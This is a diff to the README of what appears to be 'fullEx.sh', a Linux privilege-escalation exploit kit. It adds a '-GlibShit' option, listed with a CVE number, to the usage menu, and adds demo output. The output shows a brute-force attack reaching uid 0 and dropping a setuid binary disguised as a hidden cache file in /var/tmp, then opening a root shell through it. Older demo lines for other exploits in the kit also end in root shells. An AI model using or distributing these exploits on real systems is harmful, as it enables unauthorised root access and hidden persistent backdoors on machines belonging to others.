@@ -80,6 +80,7 @@ Usage: ./fullEx.sh COMMAND
    -PeditCow      Pedit Cow - CVE-2026-46331
    -DirtyClone    DirtyClone - CVE-2026-43503
    -DirtyWrap     DirtyWrap - CVE-2026-145930
+   -GlibShit      GlibShit - CVE-2026-136270
 
 ─────────────────────────────────────────────────────
                       ⚙️ Commandes
@@ -389,4 +390,30 @@ root@ubuntu2204:/home/osboxes#
 user@debian:~/fullEx$ ./fullEx.sh -DirtyWrap
 # id
 uid=0(root) gid=1000(user) groups=1000(hidden),100(users)
+```
+## 💀 GlibShit
+
+```
+user@debian:~/fullEx$ ./fullEx.sh -GlibShit
+[*] arch=x64 uid=1000 euid=1000
+[*] runtime dir: /var/tmp (suid-safe filesystem)
+[*] warning trigger: lang=de, locale=en_US.utf8, prefix=76
+[*] warning heap calibration: total=12000 residual_offset=92
+[*] warning target flags: 3 stable self-modifying chain(s)
+[+] warning-path bypass discovered: mode=bitfield su_base=0x7ffe1995a0b0 main_rsp=0x7ffe19959e50
+    flags: target=main_rsp+0x490 write16=0x11 via arg178->slot191 (slot initial off range main_rsp+0x0..+0x4662)
+[*] warning M guess=0x0000, payload=767B, output~65553B/attempt, usable=2970/4096, expected ~1/4096 attempts (12-bit stack guess, no PIE guess)
+[*] concurrent workers=32, child timeout=0.12s, warnx auth-bypass mode (no PIE guess)
+[*] 513 attempts, 1.9s, 271 attempts/s, active=32
+[*] 1024 attempts, 3.8s, 266 attempts/s, active=29
+[*] 2048 attempts, 7.7s, 265 attempts/s, active=32
+[*] 3072 attempts, 11.6s, 265 attempts/s, active=32
+[*] 4096 attempts, 15.5s, 265 attempts/s, active=32
+[*] 5120 attempts, 19.3s, 265 attempts/s, active=32
+[+] success after 5972 attempts (22.6s, 265 attempts/s)
+uid=0(root) gid=0(root) groups=0(root)
+[+] artifact: /var/tmp/.cache-19a9e57709f4.bin
+[+] run: /var/tmp/.cache-19a9e57709f4.bin -p -c 'id'
+bash-5.1# id
+uid=1000(osboxes) gid=1000(osboxes) euid=0(root) groups=1000(osboxes),24(cdrom),25(floppy),29(audio),30(dip),44(video),46(plugdev),109(netdev),112(bluetooth)
 ```
